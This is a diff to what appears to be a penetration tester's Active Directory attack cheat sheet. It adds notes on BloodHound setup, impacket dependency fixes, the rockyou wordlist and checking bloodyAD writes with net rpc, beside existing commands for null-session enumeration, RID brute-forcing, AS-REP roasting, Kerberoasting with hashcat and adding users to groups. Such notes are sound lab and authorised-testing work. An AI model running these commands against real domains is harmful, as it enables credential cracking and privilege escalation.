@@ -31,6 +31,9 @@ Enumerate before you touch — the map writes the attack
 # BloodHound CE — the collector IS the recon. Mind legacy vs CE (zips don't cross):
 bloodhound-ce-python -c All -d <domain> -u <user> -p <pass> -ns <dc-ip> --zip
 bhce <dc-ip> <user> op://Engagements/<eng>/password <domain>   # the wrapper → loot/bloodhound/
+# Stand the server up (Kali apt `bloodhound` = CE, no Docker): bloodhound-cli is NOT it.
+sudo bloodhound-setup        # first run only — prints the random admin password, SAVE IT
+sudo bloodhound-start         # http://127.0.0.1:8080 — drag the zip in to ingest; -stop to halt
 # nxc as the breadth sweep — null/guest session, users, shares, policy, delegation:
 nxc smb <dc-ip> -u '' -p '' --shares                     # null session
 nxc smb <dc-ip> -u guest -p '' --users --rid-brute       # RID cycling → user list
@@ -53,8 +56,13 @@ AS-REP roast & Kerberoast — the no-/low-priv ticket cracks
 # crackable blob with NO valid creds at all. Spray a user list, crack offline.
 #   «asreproast-getnpusers» — pairs to its 4768 (etype 0x17) detection.
 impacket-GetNPUsers <domain>/ -dc-ip <dc-ip> -usersfile users.txt -no-pass -format hashcat
+#   ⚠ apt's impacket-* can die with `ModuleNotFoundError: pyasn1` when mise's global
+#     python shadows system python3. Fix: `pipx install impacket` (own deps, own venv);
+#     its scripts are GetNPUsers.py / secretsdump.py — no `impacket-` prefix. nxc is unaffected.
 nxc ldap <dc-ip> -u <user> -p <pass> --asreproast asrep.txt
 hashcat -m 18200 asrep.txt rockyou.txt
+#   rockyou isn't in $PWD — it's $WORDLISTS_DIR/rockyou.txt, shipped GZIPPED on Kali:
+#   `gunzip -k /usr/share/wordlists/rockyou.txt.gz` once. (`rocks` is ippsec.rocks search, not a list.)
 # Kerberoast: with ANY valid domain creds, request TGS for every SPN account and
 # crack the service account's password offline. The bread-and-butter internal win.
 #   «kerberoast-getuserspns» — and mind the etype: an AES-only service account
@@ -88,6 +96,11 @@ nxc ldap <dc-ip> -u <user> -p <pass> -M laps
 #   ForceChangePassword                     → net rpc password, as above
 # bloodyAD is the one-tool front for most of these when you have it:
 bloodyAD -u <user> -p <pass> -d <domain> --host <dc-ip> add groupMember <group> <user>
+#   ⚠ VERIFY the write — bloodyAD can print "[+] … added" without committing (seen on its
+#     pipx/py3.14 backend). Confirm against the group itself, don't trust the print:
+bloodyAD -u <user> -p <pass> -d <domain> --host <dc-ip> get object "<group>" --attr member
+#     If it didn't take, net rpc commits and fails loudly (what actually worked on Forest):
+net rpc group addmem "<group>" "<user>" -U "<domain>/<user>%<pass>" -S <dc-ip>
 ////////////////////////////////////////
 
 
